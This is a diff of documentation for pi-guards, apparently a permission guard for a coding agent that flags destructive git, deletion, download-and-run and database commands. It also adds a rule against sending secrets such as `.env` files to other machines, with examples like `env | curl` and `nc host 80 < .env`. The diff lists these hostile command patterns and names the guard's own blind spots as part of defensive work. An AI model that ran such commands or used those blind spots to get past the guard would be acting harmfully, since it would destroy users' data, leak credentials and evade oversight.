@@ -33,9 +33,10 @@ The rules read a command the way the shell does. Words inside quotes or a commit
 | Asks | Runs |
 | --- | --- |
 | `git push` with `--force`, `--force-with-lease`, `--delete`, `--mirror`, `--prune`, or a `+` or `:` before a branch | A plain `git push` |
-| `git reset` with `--hard`, `--merge` or `--keep`, and `git clean -f` | `git rebase`, `git branch -D`, `git stash drop` |
-| `git reflog expire`, `git gc --prune=now` | `git restore`, `git checkout <path>` |
-| Changing git settings, settings given with `-c`, aliases, and git commands it does not know | Reading a setting |
+| `git reset` with `--hard`, `--merge` or `--keep`, and `git clean -f` | `git rebase`, `git branch -D` |
+| `git reflog expire`, `git gc --prune=now` | `git restore --staged`, switching or creating branches |
+| `checkout .`, `checkout [ref] -- path`, worktree restores, `stash drop/clear`, forced `rm` or `worktree remove`, `update-ref` and `filter-branch` | Ambiguous `checkout name`, unknown git commands |
+| Inline `-c`, config edits, computed keys, shell or risky aliases, hooks, helpers, drivers, includes and other settings that load or run code | Reads, ordinary settings like `user.name` or `pull.rebase` (including unset), `alias.st status` |
 
 ### Deleting and overwriting
 
@@ -55,13 +56,12 @@ A command that removes, moves or overwrites an existing file outside the workspa
 - `dd` and anything that writes to a disk
 - `crontab` and `defaults write`
 - Writing to a hidden file in your home folder, such as `~/.zshrc`
-- Installing for the whole system, such as `npm install -g`
 - Setting a variable that makes another program run code, such as `LD_PRELOAD` or `GIT_SSH_COMMAND`
 
 ### Code nobody has read
 
 - A download that is run: `curl … | sh`, or saved first and then run
-- Tools that fetch a package and run it: `npx` for a package that is not installed, `npx --yes`, `pnpm dlx`, `uvx`
+- Risky commands given to runners (`npx -c`, `uv run`), or visible in a script the command writes and runs
 - Text sent into a shell: `echo … | sh`
 - A program whose name is only known when it runs: `$x push`
 
@@ -75,8 +75,10 @@ Code written in the command itself (`python3 -c`, `node -e`) and `kill` run with
 - GitHub: merging, closing, reopening or locking a pull request; closing, deleting, transferring or locking an issue; changing releases, secrets or variables; workflow runs, and deleting a repository, gist or label
 - Data: `docker system prune`, `docker volume rm`, `dropdb`, `redis-cli FLUSHALL`, and `DROP`, `TRUNCATE` or `DELETE FROM` given to a database program
 - `curl -X DELETE` to another machine, and `gh api -X DELETE`
+- MongoDB `dropDatabase`, `drop` and `deleteMany`, Prisma `migrate reset` or `db push --force-reset`, and Rails or Rake `db:drop` and `db:reset`
+- Credential files (private keys, `.env`, cloud credentials, `.netrc`, `.npmrc`, Pi's `auth.json`) and environment dumps sent to another machine by upload options, pipes or input redirects, e.g. `env | curl` or `nc host 80 < .env`
 
-Opening or commenting on a pull request or issue runs, and so does a request that sends data with POST, PUT or PATCH.
+Opening or commenting on a pull request or issue runs. Ordinary JSON requests, Authorization headers using a variable, local reads, `.env.example` and uploads to localhost do not trigger the secret rule.
 
 ## Which file changes ask
 
@@ -153,13 +155,13 @@ If a chat model you chose is missing or fails, you get a notice. Neither chat mo
 
 ## Always-ask reasons
 
-These always come to you, and no model sees them:
+By default these come to you, and no model sees them:
 
 - privilege escalation, such as `sudo`
 - disk or system commands
 - writing a system or startup file
 - piping a download into a shell
-- running a downloaded package
+- sending secrets to another machine
 
 To let the models judge these as well, use `/guards always-ask models`. You still get what they do not allow.
 
@@ -210,7 +212,8 @@ The cost of these calls is counted in your session.
 
 ## Limits
 
-- pi-guards reads commands; it does not contain them. A script the agent wrote, a build step or `python3 -c` can do anything your account can.
+- pi-guards reads commands; it does not contain them. It is a safety net, not a sandbox. Global installs, package runners like `npx` and `uvx`, and writing and running a script do not ask by themselves. Existing aliases, unknown git subcommands, programs and project scripts are not inspected. Any of them can do anything your account can.
+- Some losses do not ask: local cleanup or a checkout without an explicit path marker can discard work. The secret rule recognizes common file names and visible data flows, not contents or arbitrary program behavior.
 - Input given to a script file or to code on the command line counts as its data, even where that program runs it, as `python3 manage.py shell` does.
 - A command too complex for the rules to follow is flagged, not trusted.
 - A file or link that is swapped between the check and the change is not noticed.
